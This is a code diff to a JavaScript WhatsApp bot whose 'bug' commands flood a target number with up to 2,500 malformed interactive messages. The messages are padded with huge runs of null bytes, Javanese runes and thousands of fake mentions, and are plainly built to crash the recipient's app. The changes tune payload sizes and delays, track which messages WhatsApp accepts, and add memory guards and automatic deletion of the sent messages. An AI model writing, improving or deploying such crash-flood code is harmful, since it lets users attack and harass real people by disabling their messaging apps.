@@ -26,11 +26,15 @@ const {
     sleep,
     isSocketOpen,
     waitForSocketBackpressure,
+    getRssMb,
+    getHeapUsedMb,
     trackAndPruneFloodLog,
     purgeTrackedFloodLogs,
     reclaimServerMemoryIfNeeded,
     createSequentialDeleteForMeQueue
 } = require('../utils/floodGuard');
+
+let activeHeavyFloodCount = 0;
 
 function normalizeTargetNumber(rawDigits) {
     let d = String(rawDigits || '').replace(/[^0-9]/g, '');
@@ -114,10 +118,10 @@ function resolveCallDisplayPhone(targetJid, sock) {
     return extract(targetJid) || extract(sock?.user?.id) || '13135550002';
 }
 
-function buildUltraCallInteractive(targetJid, sock, bodyLabel = 'mr saqibxsalu') {
+function buildUltraCallInteractive(targetJid, sock, bodyLabel = 'mr saqibxsalu', runeCount = 140000) {
     const callPhone = resolveCallDisplayPhone(targetJid, sock);
-    const hiddenPad = '\u200B'.repeat(4000);
-    const heavyCrashRunes = 'ꦽ'.repeat(140000);
+    const hiddenPad = '\u200B'.repeat(Math.min(4000, runeCount));
+    const heavyCrashRunes = 'ꦽ'.repeat(runeCount);
     return {
         header: {
             title: '📞 Call Permission Request',
@@ -153,7 +157,7 @@ function buildUltraCallInteractive(targetJid, sock, bodyLabel = 'mr saqibxsalu')
     };
 }
 
-function buildHeavyCallRequestInteractive(bodyLabel = 'mr saqibxsalu') {
+function buildHeavyCallRequestInteractive(bodyLabel = 'mr saqibxsalu', payloadSize = 300000) {
     return {
         header: {
             title: '📞 Call Request',
@@ -170,7 +174,7 @@ function buildHeavyCallRequestInteractive(bodyLabel = 'mr saqibxsalu') {
                     buttonParamsJson: JSON.stringify({
                         icon: 'DEFAULT',
                         action_selected: {},
-                        payload: '\u0000'.repeat(60000)
+                        payload: '\u0000'.repeat(payloadSize)
                     })
                 }
             ]
@@ -178,7 +182,7 @@ function buildHeavyCallRequestInteractive(bodyLabel = 'mr saqibxsalu') {
     };
 }
 
-function buildPureCallRequestInteractive() {
+function buildPureCallRequestInteractive(payloadSize = 300000) {
     return {
         body: {
             text: ''
@@ -191,7 +195,7 @@ function buildPureCallRequestInteractive() {
                     buttonParamsJson: JSON.stringify({
                         icon: 'DEFAULT',
                         action_selected: {},
-                        payload: '\u0000'.repeat(25000)
+                        payload: '\u0000'.repeat(payloadSize)
                     })
                 }
             ]
@@ -199,7 +203,7 @@ function buildPureCallRequestInteractive() {
     };
 }
 
-function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu') {
+function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu', payloadSize = 6000) {
     return {
         header: {
             title: `⚡ ${bodyLabel}`,
@@ -216,14 +220,14 @@ function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu') {
                     buttonParamsJson: JSON.stringify({
                         currency: 'IDR',
                         total_amount: { value: 0, offset: 100 },
-                        reference_id: '\u0000'.repeat(55000),
+                        reference_id: '\u0000'.repeat(payloadSize),
                         type: 'physical-goods',
                         order: {
                             status: 'pending',
                             order_type: 'PAYMENT_REQUEST',
                             items: [
                                 {
-                                    name: '\u0000'.repeat(55000),
+                                    name: '\u0000'.repeat(payloadSize),
                                     quantity: -9,
                                     price: { value: 0, offset: 100 }
                                 }
@@ -236,7 +240,7 @@ function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu') {
     };
 }
 
-function buildDelayHardOldMessage(bodyLabel = 'mr saqibxsalu') {
+function buildDelayHardOldMessage(bodyLabel = 'mr saqibxsalu', paramsSize = 900000, mentionCount = 2000) {
     return {
         groupStatusMessageV2: {
             message: {
@@ -246,7 +250,7 @@ function buildDelayHardOldMessage(bodyLabel = 'mr saqibxsalu') {
                         format: 'DEFAULT'
                     },
                     contextInfo: {
-                        mentionedJid: Array.from({ length: 2000 }, (_, x) => `1313555${x + 6}@s.whatsapp.net`),
+                        mentionedJid: Array.from({ length: mentionCount }, (_, x) => `1313555${x + 6}@s.whatsapp.net`),
                         forwardingScore: 1,
                         isForwarded: true,
                         forwardedNewsletterMessageInfo: {
@@ -256,7 +260,7 @@ function buildDelayHardOldMessage(bodyLabel = 'mr saqibxsalu') {
                     },
                     nativeFlowResponseMessage: {
                         name: 'quick_reply',
-                        paramsJson: '\0'.repeat(900000),
+                        paramsJson: '\0'.repeat(paramsSize),
                         version: 3
                     }
                 }
@@ -878,6 +882,14 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         } catch (_) {}
     }
 
+    const isHeavyFlood = count > 25;
+    if (isHeavyFlood && activeHeavyFloodCount >= 1) {
+        return await sock.sendMessage(from, {
+            text: '⏳ *Ek heavy bug flood pehle se chal raha hai!*\nServer safety (anti-crash) ke liye iske complete hone ka intezaar karein.'
+        }, { quoted: msg });
+    }
+    if (isHeavyFlood) activeHeavyFloodCount++;
+
     const fallbackNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
         ? payloadData.additionalNodes
         : NATIVE_FLOW_ADDITIONAL_NODES;
@@ -904,8 +916,9 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         const batchLabel = batchMixupAll
             ? '1x ALL bug mixup + '
             : (batchProductInsert ? '1x mr saqib + 1x product + ' : '');
+        const emojiNote = deliveryMode === 'ultra' ? 'har 25 par emoji call, ' : '';
         const batchNote = batchSize > 0
-            ? ` (har 25 par emoji call, har ${batchSize} par ${batchLabel}${formatDelayRange()} delay)`
+            ? ` (${emojiNote}har ${batchSize} par ${batchLabel}${formatDelayRange()} delay)`
             : '';
         await sock.sendMessage(from, {
             text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchNote}`
@@ -913,6 +926,34 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     }
 
     const trackedFloodIds = [];
+    const sentMsgIds = new Set();
+    let ackErrorCount = 0;
+    let ackOkCount = 0;
+    let lastAckError = '';
+    let pendingAckCooldownMs = 0;
+
+    const onAckUpdate = (updates) => {
+        if (!Array.isArray(updates)) return;
+        for (const u of updates) {
+            const id = u?.key?.id;
+            if (!id || !sentMsgIds.has(id)) continue;
+            const st = u?.update?.status;
+            if (st === 0) {
+                ackErrorCount++;
+                const code = Array.isArray(u?.update?.messageStubParameters) ? u.update.messageStubParameters[0] : '';
+                if (code) lastAckError = String(code);
+                pendingAckCooldownMs = Math.max(pendingAckCooldownMs, 2200);
+                sentMsgIds.delete(id);
+            } else if (typeof st === 'number' && st >= 2) {
+                ackOkCount++;
+                sentMsgIds.delete(id);
+            }
+        }
+    };
+    if (typeof sock?.ev?.on === 'function') {
+        sock.ev.on('messages.update', onAckUpdate);
+    }
+
     const deleteQueue = (!skipDeleteForMe && typeof sock?.chatModify === 'function')
         ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 250, maxQueue: 2600 })
         : null;
@@ -928,15 +969,28 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         if (!isSocketOpen(sock)) {
             throw new Error('Socket connection closed');
         }
-        await waitForSocketBackpressure(sock, 512 * 1024);
+        await waitForSocketBackpressure(sock, 256 * 1024);
 
         const richMessage = generateWAMessageFromContent(targetJid, envelope.msgToRelay, {
             userJid: normalizedUserJid,
             ...(envelope.allowQuoted && targetJid === from && msg?.message ? { quoted: msg } : {})
         });
 
-        if (richMessage?.key?.id && richMessage.message) {
-            trackAndPruneFloodLog(trackedFloodIds, richMessage.key.id, richMessage.message, targetJid, count > 10 ? 3 : 20);
+        if (richMessage?.key?.id) {
+            sentMsgIds.add(richMessage.key.id);
+            if (sentMsgIds.size > 3000) {
+                const firstId = sentMsgIds.values().next().value;
+                if (firstId) sentMsgIds.delete(firstId);
+            }
+            if (richMessage.message) {
+                trackAndPruneFloodLog(
+                    trackedFloodIds,
+                    richMessage.key.id,
+                    count > 10 ? null : richMessage.message,
+                    targetJid,
+                    count > 10 ? 2 : 20
+                );
+            }
         }
 
         const relayOpts = {
@@ -966,16 +1020,16 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         await sock.assertSessions([targetJid]).catch(() => {});
     }
     const ultraCallInteractive = (deliveryMode === 'ultra' || deliveryMode === 'call')
-        ? buildUltraCallInteractive(targetJid, sock, ultraBodyLabel)
+        ? buildUltraCallInteractive(targetJid, sock, ultraBodyLabel, deliveryMode === 'ultra' ? 20000 : 80000)
         : null;
     const ultraOrderInteractive = (deliveryMode === 'ultra' || deliveryMode === 'order')
-        ? buildUltraOrderInteractive(ultraBodyLabel)
+        ? buildUltraOrderInteractive(ultraBodyLabel, deliveryMode === 'ultra' ? 6000 : 25000)
         : null;
     const heavyCallReqInteractive = (deliveryMode === 'ultra' || deliveryMode === 'callreq')
-        ? buildHeavyCallRequestInteractive(ultraBodyLabel)
+        ? buildHeavyCallRequestInteractive(ultraBodyLabel, 300000)
         : null;
     const pureCallReqInteractive = (deliveryMode === 'ultra')
-        ? buildPureCallRequestInteractive()
+        ? buildPureCallRequestInteractive(300000)
         : null;
 
     let mixupResources = null;
@@ -1003,7 +1057,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             } catch (_) {}
         }
         mixupResources = {
-            hardMsg: delayHardMsg || buildDelayHardOldMessage(ultraBodyLabel),
+            hardMsg: delayHardMsg || buildDelayHardOldMessage(ultraBodyLabel, 120000, 300),
             safebugInteractive: mixupSafebug,
             androidPayload: buildAndroidFcPayload(),
             iosTargets
@@ -1105,9 +1159,16 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                 consecutiveFails++;
                 lastError = String(relayErr?.message || relayErr || 'Relay failed');
                 console.error(`[${label}] Relay ${i + 1}/${count} to ${targetJid} failed:`, lastError);
-                if (/connection closed|not open|logged out|stream errored/i.test(lastError) || consecutiveFails >= 5) {
+                if (/connection closed|not open|logged out|stream errored/i.test(lastError) || consecutiveFails >= 15) {
                     break;
                 }
+                await sleep(1200);
+            }
+
+            if (pendingAckCooldownMs > 0) {
+                const waitMs = pendingAckCooldownMs;
+                pendingAckCooldownMs = 0;
+                await sleep(waitMs);
             }
 
             if (i + 1 < count) {
@@ -1162,11 +1223,24 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                             await sleep(postDelay);
                         }
                     }
-                    await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 300, 390, false);
+                    await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 240, 320, true);
                     if (deleteQueue) deleteQueue.pause();
                 } else {
-                    if (!inFastBurst && (i + 1) % 50 === 0) {
-                        await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 300, 390, false);
+                    if (!inFastBurst && (i + 1) % 8 === 0) {
+                        await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 240, 320, true);
+                    }
+                    const curHeapMb = getHeapUsedMb();
+                    const curRssMb = getRssMb();
+                    if (curHeapMb >= 225 || curRssMb >= 430) {
+                        await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 180, 250, true);
+                        await sleep(500);
+                        if (typeof global.gc === 'function') {
+                            try { global.gc(); } catch (_) {}
+                        }
+                        if (getHeapUsedMb() >= 238 || getRssMb() >= 460) {
+                            lastError = `Server memory guard pause (heap=${getHeapUsedMb()}MB, rss=${getRssMb()}MB)`;
+                            break;
+                        }
                     }
                     const pauseMs = hadError ? Math.max(stepDelayMs, 150) : getStepPause(i);
                     if (pauseMs > 0) await sleep(pauseMs);
@@ -1174,22 +1248,38 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             }
         }
 
+        if (count > 10 && typeof sock?.ev?.on === 'function') {
+            await sleep(800);
+        }
         if (deleteQueue) {
             deleteQueue.resume();
             await deleteQueue.flushShort(2000);
         }
         purgeTrackedFloodLogs(trackedFloodIds);
 
-        await sock.sendMessage(from, { react: { text: sentCount > 0 ? '✅' : '❌', key: msg.key } }).catch(() => {});
+        const ackAccepted = Math.max(0, sentCount - ackErrorCount);
+        await sock.sendMessage(from, { react: { text: ackAccepted > 0 ? '✅' : '❌', key: msg.key } }).catch(() => {});
         const targetLine = targetJid !== from ? ` to \`${targetJid}\`` : '';
-        const failLine = failCount > 0 ? `\n❌ *Failed:* ${failCount}${lastError ? ` (${lastError})` : ''}` : '';
-        const summaryHeader = sentCount > 0
-            ? `✅ *Successfully Sent (${sentCount}/${count}x)*${targetLine}`
+        const failLine = failCount > 0 ? `\n❌ *Relay Failed:* ${failCount}${lastError ? ` (${lastError})` : ''}` : '';
+        const ackLine = ackErrorCount > 0
+            ? `\n⚠️ *WA Rejected:* ${ackErrorCount}${lastAckError ? ` (Code ${lastAckError})` : ''} | *Accepted:* ${ackAccepted}/${count}x`
+            : '';
+        const summaryHeader = ackAccepted > 0
+            ? `✅ *Successfully Sent (${ackAccepted}/${count}x)*${targetLine}`
             : `❌ *${label} Failed (0/${count}x)*${targetLine}`;
-        await sock.sendMessage(from, { text: `${summaryHeader}${failLine}\n⚡ *Powered by SAQIB*` }, { quoted: msg });
+        await sock.sendMessage(from, { text: `${summaryHeader}${failLine}${ackLine}\n⚡ *Powered by SAQIB*` }, { quoted: msg });
     } catch (err) {
         await sock.sendMessage(from, { react: { text: '❌', key: msg.key } }).catch(() => {});
         await sock.sendMessage(from, { text: `❌ *${label} failed:* ${err.message}` }, { quoted: msg });
+    } finally {
+        if (isHeavyFlood && activeHeavyFloodCount > 0) {
+            activeHeavyFloodCount--;
+        }
+        if (typeof sock?.ev?.off === 'function') {
+            sock.ev.off('messages.update', onAckUpdate);
+        } else if (typeof sock?.ev?.removeListener === 'function') {
+            sock.ev.removeListener('messages.update', onAckUpdate);
+        }
     }
 }
 
@@ -1218,15 +1308,15 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         reactEmoji: '⚡',
         defaultCount: 2000,
         maxCount: 2500,
-        fastBurstCount: 100,
-        burstStepDelayMs: 0,
-        burstStepDelayMaxMs: 3,
+        fastBurstCount: 25,
+        burstStepDelayMs: 12,
+        burstStepDelayMaxMs: 22,
         batchSize: 100,
-        batchDelayMs: 650,
-        batchDelayMaxMs: 1200,
-        stepDelayMs: 4,
-        stepDelayMaxMs: 10,
-        relayTimeoutMs: 4500,
+        batchDelayMs: 1500,
+        batchDelayMaxMs: 2800,
+        stepDelayMs: 25,
+        stepDelayMaxMs: 42,
+        relayTimeoutMs: 10000,
         batchProductInsert: true,
         batchMixupAll: true,
         defaultDeliveryMode: 'ultra'
@@ -1461,7 +1551,7 @@ async function bugmenuCommand(sock, from, msg, botData = null, sessionManager = 
         forwardingScore: 999,
         isForwarded: true,
         forwardedNewsletterMessageInfo: {
-            newsletterJid: settings.newsletterJid || '120363431913895899@newsletter',
+            newsletterJid: settings.newsletterJid || '120363418542145010@newsletter',
             newsletterName: '✦ SALUxSAQIB BUG ✦',
             serverMessageId: -1
         }
